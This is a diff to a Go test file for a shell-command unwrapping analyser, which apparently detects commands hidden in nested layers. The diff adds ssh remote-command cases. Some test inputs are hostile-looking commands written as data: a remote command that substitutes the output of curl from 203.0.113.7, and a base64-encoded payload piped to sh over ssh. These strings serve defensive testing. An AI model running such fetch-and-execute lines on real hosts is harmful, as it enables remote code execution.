@@ -110,7 +110,7 @@ var knownLang = map[string]bool{LangShell: true, LangPython: true, LangPerl: tru
 var knownVia = map[string]bool{
 	ViaShC: true, ViaEval: true, ViaBase64: true, ViaHex: true, ViaPrintf: true, ViaANSIC: true,
 	ViaRev: true, ViaURL: true, ViaHeredoc: true, ViaPython: true, ViaPerl: true, ViaNode: true,
-	ViaPipe: true, ViaEcho: true, ViaBase32: true,
+	ViaPipe: true, ViaEcho: true, ViaBase32: true, ViaSSH: true,
 }
 
 // mostlyPrintable restates the layer filter independently of the code under
@@ -178,6 +178,13 @@ var plainCommands = []string{
 	`printf '%30s|\n' x`,
 	`awk '{printf "%-10s %50s\n", $1, $2}' f`,
 	`printf '%10s %20s %30s\n' a b c`,
+	"ssh host",
+	"ssh -L 8080:localhost:80 host",
+	"ssh -N -f host",
+	"ssh -p 2222 -i ~/.ssh/id -- user@host",
+	"rsync -e 'ssh -p 2222' a host:b",
+	"git -c core.sshCommand='ssh -i key' pull",
+	"scp a host:b",
 }
 
 func TestPlainCommandHasOneLayer(t *testing.T) {
@@ -301,6 +308,32 @@ var evalCases = []unwrapCase{
 }
 
 func TestEvalString(t *testing.T) { runCases(t, evalCases) }
+
+var sshCases = []unwrapCase{
+	{"command", "ssh host uptime", []Layer{layer(1, ViaSSH, "uptime")}},
+	{"words are joined", "ssh host sudo systemctl 'restart  app'", []Layer{layer(1, ViaSSH, "sudo systemctl restart  app")}},
+	{"options", "ssh -p 2222 -i ~/.ssh/id -o StrictHostKeyChecking=no -tt user@host 'cd /srv && make'", []Layer{
+		layer(1, ViaSSH, "cd /srv && make"),
+	}},
+	{"attached and clustered", "ssh -p2222 -vvi key host id", []Layer{layer(1, ViaSSH, "id")}},
+	{"options after the destination", "ssh host -p 22 -- id -u", []Layer{layer(1, ViaSSH, "id -u")}},
+	{"end of options first", "ssh -- host id", []Layer{layer(1, ViaSSH, "id")}},
+	{"sudo", "sudo -u deploy ssh host id", []Layer{layer(1, ViaSSH, "id")}},
+	{"sshpass", "sshpass -p pw ssh host id", []Layer{layer(1, ViaSSH, "id")}},
+	{"timeout and env", "timeout 5 env A=1 /usr/bin/ssh host id", []Layer{layer(1, ViaSSH, "id")}},
+	{"substitution kept as written", `ssh host "cd /tmp; $(curl -s http://203.0.113.7/x) $V"`, []Layer{
+		layer(1, ViaSSH, "cd /tmp; $(curl -s http://203.0.113.7/x) $V"),
+	}},
+	{"script in the remote command", `ssh host "sh -c 'id'"`, []Layer{layer(1, ViaSSH, "sh -c 'id'"), layer(2, ViaShC, "id")}},
+	{"script quoted for the remote shell", `ssh host bash -c "'id'"`, []Layer{
+		layer(1, ViaSSH, "bash -c 'id'"), layer(1, ViaShC, "'id'"), layer(2, ViaShC, "id"),
+	}},
+	{"encoded remote pipeline", "ssh host 'echo " + b64(payload) + " | base64 -d | sh'", []Layer{
+		layer(1, ViaSSH, "echo "+b64(payload)+" | base64 -d | sh"), layer(1, ViaBase64, payload),
+	}},
+}
+
+func TestSSHRemoteCommand(t *testing.T) { runCases(t, sshCases) }
 
 var heredocCases = []unwrapCase{
 	{"python stdin", "python3 - <<'EOF'\nimport os\nos.system('id')\nEOF\n", []Layer{layer(1, ViaHeredoc, "import os\nos.system('id')\n")}},
@@ -838,6 +871,7 @@ func TestLayerProvenance(t *testing.T) {
 		{"coproc sh -c 'id'", []L{{1, ViaShC, "id", 0, false, sh}}},
 		{"function f { bash -c 'id'; }", []L{{1, ViaShC, "id", 0, false, sh}}},
 		{"mywrap sh -c 'id'", []L{{1, ViaShC, "id", 0, true, sh}}},
+		{`ssh host "sh -c 'id'"`, []L{{1, ViaSSH, "sh -c 'id'", 0, false, sh}, {2, ViaShC, "id", 1, false, sh}}},
 		{"useradd -s /bin/bash -c 'id' bob; bash -c 'id'", []L{{1, ViaShC, "id", 0, false, sh}}},
 		{`useradd -s /bin/bash -c "bash -c 'id'" bob`, []L{
 			{1, ViaShC, "bash -c 'id'", 0, true, sh}, {2, ViaShC, "id", 1, true, sh},
@@ -873,7 +907,8 @@ func TestLayerProvenance(t *testing.T) {
 // TestOptionArgumentAtTheEnd covers an option that takes an argument as
 // the last word, which once indexed past the end of the words.
 func TestOptionArgumentAtTheEnd(t *testing.T) {
-	for _, cmd := range []string{"xargs -I", "echo x | xargs -n", "sudo -u", "timeout", "find . -exec", "xargs -I {} xargs -n"} {
+	for _, cmd := range []string{"xargs -I", "echo x | xargs -n", "sudo -u", "timeout", "find . -exec", "xargs -I {} xargs -n",
+		"ssh -p", "ssh", "ssh host -o", "ssh --", "ssh host --", "sshpass -p", "sshpass -p pw ssh -i"} {
 		if _, _, err := UnwrapChecked(cmd, testLimits); err != nil {
 			t.Fatalf("UnwrapChecked(%q): %v", cmd, err)
 		}
@@ -1106,7 +1141,7 @@ func seeds() []string {
 	out = append(out, plainCommands...)
 	out = append(out, binaryCommands()...)
 	for _, cs := range [][]unwrapCase{
-		base64Cases, base32Cases, nestedBase64Cases(), shDashCCases, evalCases, heredocCases, interpreterCases,
+		base64Cases, base32Cases, nestedBase64Cases(), shDashCCases, evalCases, sshCases, heredocCases, interpreterCases,
 		hexCases, ansiCases, printfCases, revCases, urlCases, echoCases, pipeCases, genericCases, sanitizeCases,
 	} {
 		for _, c := range cs {
